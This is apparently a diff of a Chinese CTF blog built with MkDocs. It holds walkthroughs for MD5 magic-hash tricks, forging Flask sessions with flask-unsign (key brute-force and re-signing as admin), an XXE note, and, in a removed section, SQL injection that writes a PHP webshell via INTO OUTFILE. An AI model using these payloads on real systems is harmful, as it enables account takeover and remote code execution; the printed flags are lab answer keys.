+</span><span id="__span-63-2"><a id="__codelineno-63-2" name="__codelineno-63-2" href="#__codelineno-63-2"></a>
+</span><span id="__span-63-3"><a id="__codelineno-63-3" name="__codelineno-63-3" href="#__codelineno-63-3"></a><span class="c1"># 第一关：自指 0e</span>
+</span><span id="__span-63-4"><a id="__codelineno-63-4" name="__codelineno-63-4" href="#__codelineno-63-4"></a><span class="n">s</span> <span class="o">=</span> <span class="s2">"0e215962017"</span>
+</span><span id="__span-63-5"><a id="__codelineno-63-5" name="__codelineno-63-5" href="#__codelineno-63-5"></a><span class="n">h</span> <span class="o">=</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()</span>
+</span><span id="__span-63-6"><a id="__codelineno-63-6" name="__codelineno-63-6" href="#__codelineno-63-6"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"原文      :"</span><span class="p">,</span> <span class="n">s</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">s</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">s</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
+</span><span id="__span-63-7"><a id="__codelineno-63-7" name="__codelineno-63-7" href="#__codelineno-63-7"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"md5(原文) :"</span><span class="p">,</span> <span class="n">h</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">h</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">h</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
+</span><span id="__span-63-8"><a id="__codelineno-63-8" name="__codelineno-63-8" href="#__codelineno-63-8"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"数值比较   :"</span><span class="p">,</span> <span class="nb">float</span><span class="p">(</span><span class="n">s</span><span class="p">)</span> <span class="o">==</span> <span class="nb">float</span><span class="p">(</span><span class="n">h</span><span class="p">))</span>
+</span><span id="__span-63-9"><a id="__codelineno-63-9" name="__codelineno-63-9" href="#__codelineno-63-9"></a>
+</span><span id="__span-63-10"><a id="__codelineno-63-10" name="__codelineno-63-10" href="#__codelineno-63-10"></a><span class="c1"># 第二关：raw 模式</span>
+</span><span id="__span-63-11"><a id="__codelineno-63-11" name="__codelineno-63-11" href="#__codelineno-63-11"></a><span class="n">raw</span> <span class="o">=</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="sa">b</span><span class="s2">"ffifdyop"</span><span class="p">)</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">())</span>
+</span><span id="__span-63-12"><a id="__codelineno-63-12" name="__codelineno-63-12" href="#__codelineno-63-12"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"ffifdyop 的 md5 原始字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">)</span>
+</span><span id="__span-63-13"><a id="__codelineno-63-13" name="__codelineno-63-13" href="#__codelineno-63-13"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"前六字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">[:</span><span class="mi">6</span><span class="p">])</span>
 </span></code></pre></div>
 </details>
 <details class="note">
@@ -5401,28 +5593,28 @@
 <h3 id="_1"><a class="toclink" href="../../nssround13-flask-jwt/#_1">题目概述</a></h3>
 <p><strong>题名本身就是提示：<code>flask?jwt?</code>——它在问你，这个 session 到底是 Flask 的还是 JWT 的。</strong></p>
 <p><strong>这两者长得像（都是一串点分段的 base64），但</strong>处理方式完全不同<strong>：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a>JWT             三段，第一段是 {"alg":"HS256",...}
-</span><span id="__span-22-2"><a id="__codelineno-22-2" name="__codelineno-22-2" href="#__codelineno-22-2"></a>Flask session   三段或四段，解出来是 {"_fresh":true,...}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>JWT             三段，第一段是 {"alg":"HS256",...}
+</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>Flask session   三段或四段，解出来是 {"_fresh":true,...}
 </span></code></pre></div>
 <p><strong>先分辨清楚，再决定用哪套工具——这一步能省掉大量瞎试。</strong></p>
 <hr />
 <h3 id="_2"><a class="toclink" href="../../nssround13-flask-jwt/#_2">解题过程</a></h3>
 <h4 id="step-1-session"><a class="toclink" href="../../nssround13-flask-jwt/#step-1-session">Step 1：注册个账号，看 session</a></h4>
 <p><strong>随便注册、登录，抓包看 cookie：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a>session=eyJfZnJlc2giOnRydWUs...
+<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>session=eyJfZnJlc2giOnRydWUs...
 </span></code></pre></div>
 <p><strong>它是三段式，而且解出来是 Python 字典的键名（<code>_fresh</code>、<code>_user_id</code>）——这是 Flask 的 session，不是 JWT。</strong></p>
 <p><strong>用 flask-unsign 解：</strong></p>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
 </span></code></pre></div>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a><span class="p">{</span><span class="s1">'_fresh'</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
-</span><span id="__span-25-2"><a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a> <span class="s1">'_id'</span><span class="p">:</span> <span class="s1">'ae8e9db8fb729eeafed37232050214fccc9622e0659ecd9f43975a2a49ca9e26c0f81ca580bf3fe07a890e68021b5b54fffe0e2bc8cb86a30e503a402acbbd02'</span><span class="p">,</span>
-</span><span id="__span-25-3"><a id="__codelineno-25-3" name="__codelineno-25-3" href="#__codelineno-25-3"></a> <span class="s1">'_user_id'</span><span class="p">:</span> <span class="s1">'2'</span><span class="p">}</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="p">{</span><span class="s1">'_fresh'</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+</span><span id="__span-3-2"><a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a> <span class="s1">'_id'</span><span class="p">:</span> <span class="s1">'ae8e9db8fb729eeafed37232050214fccc9622e0659ecd9f43975a2a49ca9e26c0f81ca580bf3fe07a890e68021b5b54fffe0e2bc8cb86a30e503a402acbbd02'</span><span class="p">,</span>
+</span><span id="__span-3-3"><a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a> <span class="s1">'_user_id'</span><span class="p">:</span> <span class="s1">'2'</span><span class="p">}</span>
 </span></code></pre></div>
 <p><strong>三个键：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>_fresh    这次是不是刚登录的
-</span><span id="__span-26-2"><a id="__codelineno-26-2" name="__codelineno-26-2" href="#__codelineno-26-2"></a>_id       会话 id（Flask-Login 用来绑定会话）
-</span><span id="__span-26-3"><a id="__codelineno-26-3" name="__codelineno-26-3" href="#__codelineno-26-3"></a>_user_id  当前用户编号 ← 要改的就是它
+<div class="language-text highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>_fresh    这次是不是刚登录的
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>_id       会话 id（Flask-Login 用来绑定会话）
+</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a>_user_id  当前用户编号 ← 要改的就是它
 </span></code></pre></div>
 <h4 id="step-2-flag-admin"><a class="toclink" href="../../nssround13-flask-jwt/#step-2-flag-admin">Step 2：点“获取 flag”，提示不是 admin</a></h4>
 <p><strong>说明后端在判断 <code>_user_id</code> 是不是 1。</strong></p>
@@ -5432,26 +5624,26 @@
 <p><strong>改了内容、签名对不上，服务端直接丢弃整个 session，表现得像“你没登录”。</strong></p>
 <p><strong>所以必须</strong>重新签名<strong>，而这需要 <code>SECRET_KEY</code>。</strong></p>
 <h4 id="step-4"><a class="toclink" href="../../nssround13-flask-jwt/#step-4">Step 4：一边爆破，一边找提示</a></h4>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
 </span></code></pre></div>
 <p><strong><code>--no-literal-eval</code> 是必须的</strong>：rockyou 里有纯数字行（比如 <code>123456</code>），默认会被当 Python 字面量解析成整数，然后报 <code>Secret must be a string</code>，爆破直接中断。</p>
 <p><strong>注意这一步是</strong>并行<strong>的——爆破同时去翻页面。</strong></p>
 <p><strong>在“忘记密码”页面的 HTML 源码末尾，看到一行注释：</strong></p>
-<div class="language-html highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a><span class="cm">&lt;!-- secretkey: th3flaskisfunny --&gt;</span>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="cm">&lt;!-- secretkey: th3flaskisfunny --&gt;</span>
 </span></code></pre></div>
 <p><strong>密钥直接写在页面注释里。</strong></p>
 <p><strong><code>Ctrl + C</code> 停掉爆破——不用等了。</strong></p>
 <h4 id="step-5"><a class="toclink" href="../../nssround13-flask-jwt/#step-5">Step 5：用密钥重签</a></h4>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e9db8...503a402acbbd02','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e9db8...503a402acbbd02','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
 </span></code></pre></div>
 <p><strong>三个必须注意的：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>① 整个字典都要写，不能只写 _user_id
-</span><span id="__span-30-2"><a id="__codelineno-30-2" name="__codelineno-30-2" href="#__codelineno-30-2"></a>   _fresh 和 _id 缺了，Flask-Login 认为会话不完整，直接不认
-</span><span id="__span-30-3"><a id="__codelineno-30-3" name="__codelineno-30-3" href="#__codelineno-30-3"></a>② 值保持字符串：'1' 而不是 1
-</span><span id="__span-30-4"><a id="__codelineno-30-4" name="__codelineno-30-4" href="#__codelineno-30-4"></a>③ PowerShell 里用双引号包整块，里面用单引号
+<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>① 整个字典都要写，不能只写 _user_id
+</span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a>   _fresh 和 _id 缺了，Flask-Login 认为会话不完整，直接不认
+</span><span id="__span-8-3"><a id="__codelineno-8-3" name="__codelineno-8-3" href="#__codelineno-8-3"></a>② 值保持字符串：'1' 而不是 1
+</span><span id="__span-8-4"><a id="__codelineno-8-4" name="__codelineno-8-4" href="#__codelineno-8-4"></a>③ PowerShell 里用双引号包整块，里面用单引号
 </span></code></pre></div>
 <p><strong>把输出的值替换 cookie，刷新页面再点一次“获取 flag”：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a>NSSCTF{d7cbf6c8-fe25-4fe9-a1ea-18248a2e7262}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>NSSCTF{d7cbf6c8-fe25-4fe9-a1ea-18248a2e7262}
 </span></code></pre></div>
 <hr />
 <table>
@@ -5491,14 +5683,14 @@
 <hr />
 <details class="note">
 <summary>完整流程</summary>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a><span class="c"># ① 解码</span>
-</span><span id="__span-32-2"><a id="__codelineno-32-2" name="__codelineno-32-2" href="#__codelineno-32-2"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
-</span><span id="__span-32-3"><a id="__codelineno-32-3" name="__codelineno-32-3" href="#__codelineno-32-3"></a>
-</span><span id="__span-32-4"><a id="__codelineno-32-4" name="__codelineno-32-4" href="#__codelineno-32-4"></a><span class="c"># ② 爆破（可被下面的源码提示中断）</span>
-</span><span id="__span-32-5"><a id="__codelineno-32-5" name="__codelineno-32-5" href="#__codelineno-32-5"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
-</span><span id="__span-32-6"><a id="__codelineno-32-6" name="__codelineno-32-6" href="#__codelineno-32-6"></a>
-</span><span id="__span-32-7"><a id="__codelineno-32-7" name="__codelineno-32-7" href="#__codelineno-32-7"></a><span class="c"># ③ 用泄露的密钥重签</span>
-</span><span id="__span-32-8"><a id="__codelineno-32-8" name="__codelineno-32-8" href="#__codelineno-32-8"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e...','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="c"># ① 解码</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="c"># ② 爆破（可被下面的源码提示中断）</span>
+</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
+</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a>
+</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="c"># ③ 用泄露的密钥重签</span>
+</span><span id="__span-10-8"><a id="__codelineno-10-8" name="__codelineno-10-8" href="#__codelineno-10-8"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e...','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
 </span></code></pre></div>
 </details>
 <details class="note">
@@ -5693,179 +5885,6 @@
 <p><strong>那是干扰项。</strong>flag 在文件里，不在数据库里。</p>
 <p><strong>④ 忘了 <code>LIBXML_NOENT</code></strong></p>
 <p>源码里 <code>loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD)</code> —— 少了 <code>LIBXML_NOENT</code> 实体不会被替换，你只能看到 <code>&amp;x;</code> 本身。</p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-20 16:15:00+00:00">2026-11-20</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="../sql%E6%B3%A8%E5%85%A5/" class="md-meta__link">SQL注入</a>, 
-              <a href="./" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="flag-shell"><a class="toclink" href="../../myctf-stellar-archive-sqli/">星辉魔女名鉴 — 库里没有 flag，那就写一个 shell 进去</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：SQL 注入 — <code>INTO OUTFILE</code> 写文件 getshell</p>
-<p><strong>Flag</strong>：<code>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="../../myctf-stellar-archive-sqli/#_1">题目概述</a></h3>
-<p>页面底部有个“终端”入口，进去是一块维护控制台。<strong>提示是日语的，先翻译：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>$ archive --status
-</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>[ ok ] 名鑑検索サービス: alive
-</span><span id="__span-0-3"><a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a>[warn] 端末リリース 2.4.1 (legacy ・ 未統合フロント)
-</span><span id="__span-0-4"><a id="__codelineno-0-4" name="__codelineno-0-4" href="#__codelineno-0-4"></a>
-</span><span id="__span-0-5"><a id="__codelineno-0-5" name="__codelineno-0-5" href="#__codelineno-0-5"></a>$ archive --storage
-</span><span id="__span-0-6"><a id="__codelineno-0-6" name="__codelineno-0-6" href="#__codelineno-0-6"></a>[info] エクスポート一時領域: /io/（書き込みは export 機能の実装後）
-</span><span id="__span-0-7"><a id="__codelineno-0-7" name="__codelineno-0-7" href="#__codelineno-0-7"></a>[info] 検索サービス本体は名鑑フロントから未接続
-</span></code></pre></div>
-<p><strong>翻译过来关键的就一行：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>导出临时区域：/io/（写入需在 export 功能实现后）
-</span></code></pre></div>
-<p><strong>这句话等于提前告诉你：</strong><code>/io/</code> 目录可写<strong>。</strong>后面所有操作都是围着这一句展开的。**</p>
-<hr />
-<h3 id="_2"><a class="toclink" href="../../myctf-stellar-archive-sqli/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-1">Step 1：找注入点</a></h4>
-<p><strong>页面有个筛选框，输入 <code>rarity &gt;= 3</code> 会返回一段 JSON，里面把拼好的 SQL 也打出来了：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>SELECT id, name, title, rarity, element, sig FROM witches WHERE rarity &gt;= 3 ORDER BY id ASC
-</span></code></pre></div>
-<p><strong>输一个单引号（<code>'</code>），报错——注入点确认。</strong></p>
-<h4 id="step-2"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-2">Step 2：确定列数</a></h4>
-<p><strong>原查询是 6 个字段（id, name, title, rarity, element, sig），所以 UNION 也要 6 列：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span></code></pre></div>
-<p><strong>能正常返回，说明列数对上了。</strong></p>
-<h4 id="step-3"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-3">Step 3：爆库表列</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">COLUMN_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">COLUMNS</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="k">TABLE_NAME</span><span class="o">=</span><span class="s1">'archive_notes'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong><code>-- -</code> 是注释掉后面原来的 <code>ORDER BY id ASC</code>（注意 <code>--</code> 后面必须有一个空格）。</strong></p>
-<p><strong>扫出来的表里，与题目相关的就两张：<code>witches</code>（正常数据）和 <code>archive_notes</code>（看起来像隐藏内容）。</strong></p>
-<h4 id="step-4flag"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-4flag">Step 4：库里的“flag”是假的</a></h4>
-<p><strong>读 <code>archive_notes</code>，看到这么一条：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>封存样本（校验用，非本季名鉴凭证）：MYCTF{d3c0y_4rch1v3_n0t3_d0_n0t_submit}
-</span></code></pre></div>
-<p><strong>注意它自己写着 <code>d3c0y_..._d0_n0t_submit</code>——</strong>这是<strong>诱饵</strong>，交上去就是错的。**</p>
-<p><strong>这题的 flag 不在数据库里。</strong></p>
-<h4 id="step-5"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-5">Step 5：看看能不能写文件</a></h4>
-<p><strong>既然提示说 <code>/io/</code> 可写，先确认数据库的写权限目录：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>返回：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>/var/www/html/io/
-</span></code></pre></div>
-<p><strong><code>@@secure_file_priv</code> 就是 MySQL/MariaDB 允许 <code>INTO OUTFILE</code> 写入的目录——和终端里那行提示</strong>完全对上<strong>了。</strong></p>
-<p><strong>这说明出题人是故意把这条路留给你。</strong></p>
-<h4 id="step-6-webshell"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-6-webshell">Step 6：写一个 webshell</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>几个必须注意的地方：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a>① 路径用 @@secure_file_priv 给的那个，不能写别处
-</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>② INTO OUTFILE 不能覆盖已存在的文件（第一次写才成功，重写要换文件名）
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a>③ 引号要小心：MySQL 写入时会把 " 转义成 \"，
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a>   一旦变成 $_GET[\"cmd\"] 就是 PHP 语法错误 → 页面 500
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a>④ 所以用 $_GET[0] 这种不带引号的写法最保险
-</span></code></pre></div>
-<p><strong>访问：</strong></p>
